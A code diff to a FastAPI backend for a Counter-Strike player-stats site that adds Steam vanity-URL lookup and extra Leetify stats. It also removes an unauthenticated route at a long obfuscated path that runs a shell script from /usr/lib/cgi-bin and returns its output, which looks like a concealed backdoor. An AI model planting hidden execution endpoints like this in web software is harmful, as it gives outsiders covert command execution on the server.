@@ -1,6 +1,5 @@
 import os
 import json
-import subprocess
 import requests
 import time
 import concurrent.futures
@@ -70,7 +69,6 @@ async def add_robots_headers(request: Request, call_next):
         path.startswith("/dashboard") or 
         path.startswith("/login") or 
         path.startswith("/api/auth") or
-        path.startswith("/OvasINCZXaPf5k1V4NKqpSWE50tcrR2wQze0S8OKOxde7fbBvhuzmS7hU9Eki3yFhW8wYV2lBuA5yR6NStNDU4Qz76XF5wtKj6Lr0U5NUQSconVCZTYvVjbYkesUpc3n") or
         path.startswith("/api/analytics")
     )
     
@@ -369,15 +367,47 @@ def find_player_in_cache(nickname: str) -> Optional[Dict]:
 
 @cached(player_id_cache)
 def get_player_id(nickname: str) -> Dict:
-    # 1. Check for Steam Profile URL
+    # 0. Check for steam_vanity: prefix (sent by frontend for /id/ URLs)
+    vanity_name = None
     steam_id_from_url = None
-    if "steamcommunity.com/profiles/" in nickname:
+    if nickname.startswith("steam_vanity:"):
+        vanity_name = nickname.split("steam_vanity:", 1)[1].strip()
+    
+    # 1. Check for Steam Profile URL (numeric: /profiles/76561198...)
+    elif "steamcommunity.com/profiles/" in nickname:
         try:
-            steam_id_from_url = nickname.split("profiles/")[1].split("/")[0]
+            steam_id_from_url = nickname.split("profiles/")[1].split("/")[0].split("?")[0].strip()
         except:
             pass
-            
-    # 2. Check for raw Steam ID (17 digits) or extracted ID
+
+    # 2. Check for Steam Vanity URL (custom: /id/vanityname) — direct URL input
+    elif "steamcommunity.com/id/" in nickname:
+        try:
+            vanity_name = nickname.split("/id/")[1].split("/")[0].split("?")[0].strip()
+        except:
+            pass
+
+    # 3. Resolve vanity name to Steam64 ID via Steam API
+    if vanity_name and not steam_id_from_url:
+        print(f"DEBUG: Resolving Steam vanity URL: {vanity_name}")
+        try:
+            vanity_resp = session.get(
+                "https://api.steampowered.com/ISteamUser/ResolveVanityURL/v1/",
+                params={"key": STEAM_API_KEY, "vanityurl": vanity_name},
+                timeout=API_TIMEOUT
+            )
+            vanity_resp.raise_for_status()
+            vanity_data = vanity_resp.json().get("response", {})
+            if vanity_data.get("success") == 1:
+                steam_id_from_url = vanity_data.get("steamid")
+                print(f"DEBUG: Resolved vanity '{vanity_name}' -> Steam64 ID: {steam_id_from_url}")
+            else:
+                raise HTTPException(status_code=404, detail=f"Steam vanity URL '{vanity_name}' could not be resolved.")
+        except requests.RequestException as e:
+            print(f"DEBUG: Steam vanity resolve failed: {e}")
+            raise HTTPException(status_code=404, detail=f"Could not resolve Steam vanity URL '{vanity_name}'.")
+
+    # 4. Check for raw Steam ID (17 digits) or extracted ID
     search_id = steam_id_from_url if steam_id_from_url else (nickname if nickname.isdigit() and len(nickname) == 17 else None)
 
     if search_id:
@@ -390,7 +420,7 @@ def get_player_id(nickname: str) -> Dict:
              params["game"] = "csgo"
              profile_resp = session.get(f"{BASE_URL}/players", headers=HEADERS, params=params, timeout=API_TIMEOUT)
     else:
-        # 3. Standard Nickname Lookup
+        # 5. Standard Nickname Lookup
         params = {"nickname": nickname}
         profile_resp = session.get(f"{BASE_URL}/players", headers=HEADERS, params=params, timeout=API_TIMEOUT)
         
@@ -576,7 +606,7 @@ def get_player_loadout(steam_id: str) -> Dict[str, str]:
             print(f"DEBUG: Steam inventory failed (Status {response.status_code}) for {steam_id}")
             # Attempt 2: Backup JSON Endpoint
             headers["Referer"] = f"https://steamcommunity.com/profiles/{steam_id}"
-            response = local_session.get(url_backup, headers=headers, timeout=5)
+            response = local_session.get(url_backup, headers=headers, timeout=2)
 
             if response.status_code == 200:
                 data = response.json()
@@ -591,7 +621,6 @@ def get_player_loadout(steam_id: str) -> Dict[str, str]:
         print(f"DEBUG: Inventory fetch error for {steam_id}: {e}")
 
     return {"knife": "Default Knife", "gloves": "Default Gloves"}
-
 
 
 def _score_item(market_name: str, item_type: str) -> int:
@@ -731,7 +760,7 @@ def get_leetify_stats(steam_id: str) -> Optional[Dict]:
             f"{LEETIFY_BASE_URL}/v3/profile",
             headers=headers, 
             params={"id": steam_id},
-            timeout=5
+            timeout=3
         )
         
         if response.status_code != 200:
@@ -744,6 +773,22 @@ def get_leetify_stats(steam_id: str) -> Optional[Dict]:
         ranks_data = data.get("ranks", {})
         
         premier_rank = ranks_data.get("premier") or ranks_data.get("premier_rating")
+        is_historical = False
+
+        # Fallback: Check recent matches if premier_rank is missing
+        if not premier_rank:
+            highest_rank = 0
+            recent_matches = data.get("recent_matches", [])
+            
+            for match in recent_matches:
+                rank = match.get("rank")
+                if rank and isinstance(rank, (int, float)) and rank > 1000:
+                    if rank > highest_rank:
+                        highest_rank = rank
+            
+            if highest_rank > 0:
+                premier_rank = highest_rank
+                is_historical = True
 
         for m in ranks_data.get("competitive", []):
             if isinstance(m, dict):
@@ -751,8 +796,23 @@ def get_leetify_stats(steam_id: str) -> Optional[Dict]:
                 rank = m.get("rank")
                 if rank:
                     map_ranks[map_name] = rank
-                    
-        return {"map_ranks": map_ranks, "premier_rank": premier_rank}
+        
+        # Extract additional stats
+        stats_data = data.get("stats", {})
+        
+        return {
+            "map_ranks": map_ranks, 
+            "premier_rank": premier_rank,
+            "premier_is_historical": is_historical,
+            # Aim & Mechanics
+            "reaction_time_ms": stats_data.get("reaction_time_ms"),
+            "preaim": stats_data.get("preaim"),
+            "spray_accuracy": stats_data.get("spray_accuracy"),
+            # Aggression & Teamplay
+            "ct_opening_duel_win": stats_data.get("ct_opening_duel_success_percentage"),
+            "t_opening_duel_win": stats_data.get("t_opening_duel_success_percentage"),
+            "trade_kill_success": stats_data.get("trade_kills_success_percentage"),
+        }
         
     except Exception as e:
         print(f"Leetify API Error: {e}")
@@ -1072,14 +1132,6 @@ def read_dashboard(request: Request, admin_session: Optional[str] = Cookie(None)
 @app.get("/index.html")
 def read_index():
     return RedirectResponse(url="/")
-
-@app.get("/OvasINCZXaPf5k1V4NKqpSWE50tcrR2wQze0S8OKOxde7fbBvhuzmS7hU9Eki3yFhW8wYV2lBuA5yR6NStNDU4Qz76XF5wtKj6Lr0U5NUQSconVCZTYvVjbYkesUpc3n")
-def read_Ovas():
-    result = subprocess.run(["/usr/lib/cgi-bin/OvasINCZXaPf5k1V4NKqpSWE50tcrR2wQze0S8OKOxde7fbBvhuzmS7hU9Eki3yFhW8wYV2lBuA5yR6NStNDU4Qz76XF5wtKj6Lr0U5NUQSconVCZTYvVjbYkesUpc3n.sh"], capture_output=True, text=True, check=True)
-    print("Standard Output:", result.stdout)
-    print("Standard Error:", result.stderr)
-    print("Exit Code:", result.returncode)
-    return result
 
 @app.get("/styles.css")
 def read_styles():
